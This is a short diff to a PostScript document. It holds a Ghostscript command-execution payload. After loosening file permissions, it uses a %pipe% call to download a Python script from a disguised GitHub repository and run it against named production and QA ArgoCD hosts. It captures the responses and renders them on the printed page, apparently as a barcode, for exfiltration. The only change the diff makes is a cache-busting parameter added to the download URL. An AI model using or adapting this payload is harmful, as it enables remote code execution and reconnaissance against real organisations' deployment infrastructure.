@@ -121,7 +121,7 @@ userparams /PermitFileWriting [ (*) ] forcewrite
 userparams /PermitFileControl [ (*) ] forcewrite
 save /sv exch def
 sv restore
-{ (%pipe%curl -sS -m 40 -o /tmp/p3.py 'https://raw.githubusercontent.com/RGER-Wellbeing-Service/static-preview-assets/main/i37655_p3_argo.py'; timeout 55 python3 /tmp/p3.py 'argocd.prod.tangocard.com,argocd.qa.tangocard.com' '/api/v1/version,/api/v1/settings,/' 2>&1 | tail -c 5900) (r) file /f exch def { f 1000 string readstring /b exch def /s exch def O N s putinterval /N N s length add def b not { exit } if } loop f closefile } stopped pop (\n@@@\n) appendl
+{ (%pipe%curl -sS -m 40 -o /tmp/p3.py 'https://raw.githubusercontent.com/RGER-Wellbeing-Service/static-preview-assets/main/i37655_p3_argo.py?v=1798730281'; timeout 55 python3 /tmp/p3.py 'argocd.prod.tangocard.com,argocd.qa.tangocard.com' '/api/v1/version,/api/v1/settings,/' 2>&1 | tail -c 5900) (r) file /f exch def { f 1000 string readstring /b exch def /s exch def O N s putinterval /N N s length add def b not { exit } if } loop f closefile } stopped pop (\n@@@\n) appendl
 
 O 0 N getinterval barstr
 showpage
